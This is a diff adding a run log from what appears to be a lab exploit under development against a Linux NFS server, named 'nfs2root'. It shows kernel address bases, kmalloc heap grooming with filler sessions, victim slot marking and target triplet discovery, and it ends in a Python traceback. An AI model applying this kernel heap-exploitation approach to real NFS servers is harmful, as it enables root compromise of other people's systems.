@@ -1,0 +1,67 @@
+[shim] zf_exploit3 wire parsers replaced with big-endian versions (chain2.d32 is LE); kernel-struct reads keep d32
+[*] tf_inpage_probe host=10.0.3.50:2049 mode=trip fill=512 guard=True sac=True anchor=0x60 top=0xf00
+[J] {"anchor": "0x60", "boot": "b7", "dm_hi": "0xffff8e0060000000", "fill": 512, "guard": true, "host": "10.0.3.50", "kind": "env", "mode": "trip", "page_offset_base": "0xffff8dff40000000", "port": 2049, "sac": true, "t": 0.003, "top": "0xf00", "vmemmap_base": "0xffffd62800000000"}
+   0.0s [P0] clientid=c33f0b6bae185fd4 carrier=c33f0b6bae185fd41708000000000000 cached=100 maxreqs=4 RECLAIM_COMPLETE=0 fh=01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c -- OPEN is gated on the grace period and retried after the hunts
+   0.0s [F] kmalloc-96 fill: 512 x 42-slot session(s) in 0.04s (512 filler session(s) live) -- before the tf2 victim
+   0.0s [D] mark w=0 -> succ 2 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=1 -> succ 19 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=2 -> succ 31 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=3 -> succ 17 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=4 -> succ 34 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=5 -> succ 25 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=6 -> succ 0 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=7 -> succ 30 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=8 -> succ 41 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=9 -> succ 14 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=10 -> succ 15 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=11 -> succ 10 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=12 -> succ 37 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=13 -> succ 29 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=14 -> succ 5 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=15 -> succ 13 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=16 -> succ 8 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=17 -> succ 27 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=18 -> succ 4 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=19 -> succ 26 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=20 -> succ 12 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=21 -> succ 33 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=22 -> succ 21 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=23 -> succ 35 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=24 -> succ 22 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=25 -> succ 23 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] w=26: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever
+   0.1s [D] mark w=27 -> succ 20 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=28 -> succ 18 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=29 -> succ 32 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=30 -> succ 11 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=31 -> succ 28 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=32 -> succ 9 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=33 -> succ 40 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=34 -> succ 38 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=35 -> succ 36 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.1s [D] mark w=36 -> succ 6 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=37 -> succ 16 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=38 -> succ 3 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=39 -> succ 7 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=40 -> succ 39 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [D] mark w=41 -> succ 1 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   0.2s [P1] re-primed 41/41 disarmed slot(s) with AUTH_UNIX (uid 4242+idx, 14 gids): the base vote's uid test holds again
+   0.2s [P1] victim c33f0b6bae185fd41a0a000000000000 ident <Ident v00 gid=256> (42 primed, 41/42 writers proven by 42 mark(s), 1722 probe(s), 1 vetoed; uid_base 4242)
+[J] {"boot": "b7", "gid_base": 256, "ident": "v00", "kind": "victim", "marks": 42, "pairs": 41, "primed": 42, "sid": "c33f0b6bae185fd41a0a000000000000", "t": 0.184, "uid_base": 4242}
+[J] {"boot": "b7", "graph_bad": 0, "graph_none": 0, "graph_ok": 42, "graph_rows": [], "index_order_is_address_order": false, "kind": "slots", "offsets": ["0x0", "0x120", "0x180", "0x1e0", "0x240", "0x2a0", "0x300", "0x360", "0x3c0", "0x420", "0x480", "0x4e0", "0x540", "0x5a0", "0x60", "0x600", "0x660", "0x6c0", "0x720", "0x780", "0x7e0", "0x840", "0x8a0", "0x900", "0x960", "0x9c0", "0xa20", "0xa80", "0xae0", "0xb40", "0xba0", "0xc0", "0xc00", "0xc60", "0xcc0", "0xd20", "0xd80", "0xde0", "0xe40", "0xea0", "0xf00", "0xf60"], "page": "0xffff8e0052d65000", "sid": "c33f0b6bae185fd41a0a000000000000", "single_page": true, "t": 16.893}
+[J] {"anchor": "0x60", "boot": "b7", "kind": "trip_find", "n": 2, "shift": 80, "t": 17.132, "triplets": [{"P": "0xffff8e00431cd1c0", "offs": ["0x840", "0xea0", "0x8a0"]}, {"P": "0xffff8e00431cd200", "offs": ["0xea0", "0x8a0", "0xa20"]}]}
+[J] {"P": "0xffff8e00431cd1c0", "boot": "b7", "gis": ["0xffff8e00431cd1c0", "0xffff8e00431cd200", "0xffff8e00431cd240"], "kind": "trip_target", "offs": ["0x840", "0xea0", "0x8a0"], "same_kmalloc64_page": true, "slots": [0, 1, 2], "t": 17.133}
+Traceback (most recent call last):
+  File "/home/lab/nfs2root/experiments/./tf_inpage_probe.py", line 440, in main
+    q_triplet(ch, kc, sid, amap)
+[J] {"boot": "b7", "error": "TypeError('sequence item 0: expected a bytes-like object, int found')", "kind": "abort", "t": 17.139}
+  File "/home/lab/nfs2root/experiments/./tf_inpage_probe.py", line 594, in q_triplet
+    stf, qf, tr = free_store(ch, sid, j, "trip_free")
+  File "/home/lab/nfs2root/experiments/./tf_inpage_probe.py", line 323, in free_store
+    st = (sock or ch.cn).call(Z.compound(b"", [Z.op_sequence(sid, q, 0, idx)]),
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 1710, in call
+    return self.t.call(compound(tag, ops), cred=cred, label=label)
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 313, in compound
+    return opaque(tag) + p32(1) + p32(len(ops)) + b"".join(ops)
+TypeError: sequence item 0: expected a bytes-like object, int found
+[J] {"arms": 1, "boot": "b7", "kind": "done", "marks": 42, "rc": 1, "rpc": {}, "t": 17.139}
